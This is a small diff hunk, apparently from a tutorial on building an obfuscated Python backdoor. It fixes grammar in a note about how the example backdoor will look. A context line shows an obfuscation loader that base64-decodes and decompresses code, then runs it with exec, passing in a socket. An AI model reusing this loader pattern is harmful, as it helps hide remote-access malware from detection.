@@ -103,7 +103,7 @@ exec(zlib.decompress(base64.b64decode('''+dr+''')),{'s':'''+s+'''})
 
 Our backdoor would look like this now:
 
-(Note: This is just an example the chance of your Backdoor looking like this is so low that it practically 0)
+(Note: This is just an example. The chance of your Backdoor looking like this is so low that it is practically 0)
 
 
 ```python
